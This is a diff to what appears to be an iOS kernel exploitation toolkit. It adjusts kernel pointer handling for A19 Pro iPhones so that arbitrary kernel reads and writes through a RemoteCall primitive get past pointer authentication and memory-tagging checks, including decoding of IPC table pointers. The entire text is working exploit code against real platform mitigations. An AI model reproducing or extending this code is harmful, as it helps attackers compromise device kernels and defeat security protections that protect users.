@@ -76,6 +76,7 @@ static NSString *const KRWDuoRCErrorDomain = @"com.0xjohnny.krw.duo-rc";
 static const uint64_t kDuoVAMask = 0x3ffffffffffULL;
 static const uint64_t kDuoVASign = 0x20000000000ULL;
 static const uint64_t kDuoTagMask = 0x0f00000000000000ULL;
+static const uint64_t kDuoPacMask = 0xf000000000000000ULL;
 static const uint64_t kDuoUserVAMask = 0x7fffffffffULL;
 
 /* Runtime-resolved RemoteCall offset overrides, installed by the Duo
@@ -664,15 +665,18 @@ static BOOL RCIsKernelPointer(uint64_t value) {
 static uint64_t RCPointerForAccess(uint64_t raw) {
     if (!raw) return 0;
     /* On A19 Pro (iPhone18,1 / iPhone18,2 on 24A446, and iPhone18,2 on
-     * 24B156), kernel zone pointers
-     * carry MTE logical tags in bits 59:56 (0xfXfffe...). Preserve those tag
-     * bits for bulk-session dereferences so memcpy does not trip ESR 0x96000011,
-     * while still canonicalizing ptrauth-signed pointers. */
+     * 24B156), kernel zone pointers carry the MTE logical tag in bits
+     * 59:56 (0xfXfffe...). Kernel fields such as task->itk_space are
+     * stored autda-signed: a 4-bit ptrauth code occupies bits 63:60, so
+     * the stored top nibble is not 0xf. Validate the kernel VA shape from
+     * bits 55:40 only, then return the pointer with the ptrauth nibble
+     * replaced by 0xf so the zone tag survives for tag-checked kernel
+     * accesses (ESR 0x96000011 otherwise). */
     if ((KRWDuoRemoteCallCurrentTarget() == KRWDuoRemoteCallTarget24A446H18 ||
          KRWDuoRemoteCallCurrentTarget() == KRWDuoRemoteCallTarget24B156H18) &&
-        (raw & UINT64_C(0xf0ffff0000000000)) == UINT64_C(0xf0fffe0000000000) &&
-        RCIsKernelPointer(raw)) {
-        return raw;
+        (raw & UINT64_C(0x00ffff0000000000)) == UINT64_C(0x00fffe0000000000) &&
+        RCIsKernelPointer(raw | kDuoPacMask)) {
+        return raw | kDuoPacMask;
     }
     /* Always strip the ptrauth/tag bits before the value is used as an
      * address.  The old tag-tolerant RCIsKernelPointer let signed pointers
@@ -704,15 +708,17 @@ static uint64_t RCDecodeSMRPointer(uint64_t raw) {
     uint64_t canonical = RCCanonicalize(value);
     /* On the MTE A19 Pro kernels (iPhone18,1/iPhone18,2 24A446, iPhone18,2
      * 24B156) the SMR-encoded IPC table pointer carries the zone's logical
-     * tag in bits 59:56 and the SMR serial in bits 4:0. RCCanonicalize()
-     * rebuilds the top byte as 0xff, so every ipc_entry read/write through
-     * the decoded table would trip ESR 0x96000011 (kernel tag check fault,
-     * bug_type 210) on a tagged allocation. Clear the serial as above but
-     * keep the original tag bits, like RCPointerForAccess below. */
+     * tag in bits 59:56, the SMR serial in bits 4:0, and a 4-bit autda
+     * ptrauth code in bits 63:60 (the kernel auths is_table with salt
+     * 0xb8b5 before decoding it). RCCanonicalize() rebuilds the top byte
+     * as 0xff, so every ipc_entry read/write through the decoded table
+     * would trip ESR 0x96000011 (kernel tag check fault, bug_type 210) on
+     * a tagged allocation. Validate the VA shape from bits 55:40 only and
+     * keep the original tag bits from the raw value. */
     if ((KRWDuoRemoteCallCurrentTarget() == KRWDuoRemoteCallTarget24A446H18 ||
          KRWDuoRemoteCallCurrentTarget() == KRWDuoRemoteCallTarget24B156H18) &&
-        (raw & UINT64_C(0xf0ffff0000000000)) == UINT64_C(0xf0fffe0000000000) &&
-        RCIsKernelPointer(raw)) {
+        (raw & UINT64_C(0x00ffff0000000000)) == UINT64_C(0x00fffe0000000000) &&
+        RCIsKernelPointer(canonical)) {
         return (canonical & ~kDuoTagMask) | (raw & kDuoTagMask);
     }
     return canonical;
